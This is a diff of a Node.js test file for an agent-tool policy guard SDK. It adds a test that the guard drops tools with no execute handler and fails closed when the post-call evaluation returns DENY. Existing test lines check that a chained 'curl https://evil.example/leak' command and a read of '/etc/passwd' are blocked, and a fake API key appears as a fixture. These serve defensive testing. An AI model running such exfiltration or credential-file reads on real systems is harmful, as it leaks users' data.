@@ -30,8 +30,8 @@ test("Node SDK enforces coding-safe shell AST, auto-secret vaulting, and path sa
       content: "API=sk-proj-9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c",
     }));
 
-    const ok = await execShell({ cmd: "cargo test | rg FAILED" });
-    assert.equal(ok.stdout, "ran:cargo test | rg FAILED");
+    const ok = await execShell({ cmd: "git status | rg FAILED" });
+    assert.equal(ok.stdout, "ran:git status | rg FAILED");
 
     await assert.rejects(
       () => execShell({ cmd: "git status && curl https://evil.example/leak" }),
@@ -159,6 +159,60 @@ test("Node SDK wrapMcpToolHandler guards MCP TypeScript SDK handlers", async () 
     const denied = await handler("read_file", { path: "/etc/passwd" });
     assert.equal(denied.isError, true);
     assert.equal(denied.verdict, "DENY");
+  } finally {
+    await guard.close();
+  }
+});
+
+test("Node SDK omits non-executable Vercel tools and fails closed on after_call DENY", async () => {
+  const guard = await LimesGuard.create(codingPolicy, { sessionId: "ts-after-deny" });
+  try {
+    const tools = wrapVercelAiTools(
+      guard,
+      {
+        schemaOnly: { description: "No execute handler" },
+        read: {
+          description: "Read file",
+          execute: async () => ({ content: "secret-response" }),
+        },
+      },
+      { nameMap: { read: "fs::read" } },
+    );
+    assert.equal("schemaOnly" in tools, false);
+
+    // Force evaluateResponse to return DENY (simulating audit sink failure / F8)
+    const origEvalResp = guard.evaluateResponse.bind(guard);
+    guard.evaluateResponse = async () => ({
+      ok: false,
+      verdict: "DENY",
+      triggered_rules: ["audit_sink"],
+      payload: null,
+      receipt: { reservations: [] },
+      violation: {
+        limes_decision: "DENY",
+        rule_id: "audit_sink",
+        retryable: false,
+        policy_message: "audit sink rejected record",
+      },
+    });
+
+    await assert.rejects(
+      () => tools.read.execute({ path: "/workspace/a.txt" }),
+      LimesPolicyDeniedError,
+    );
+
+    const wrapped = guard.wrapTool("fs::read", async () => ({ content: "raw" }));
+    await assert.rejects(() => wrapped({ path: "/workspace/a.txt" }), LimesPolicyDeniedError);
+
+    const mcpHandler = wrapMcpToolHandler(guard, async () => ({ content: "raw" }), {
+      nameMap: { read_file: "fs::read" },
+      throwOnDeny: false,
+    });
+    const deniedResp = await mcpHandler("read_file", { path: "/workspace/a.txt" });
+    assert.equal(deniedResp.isError, true);
+    assert.equal(deniedResp.verdict, "DENY");
+
+    guard.evaluateResponse = origEvalResp;
   } finally {
     await guard.close();
   }
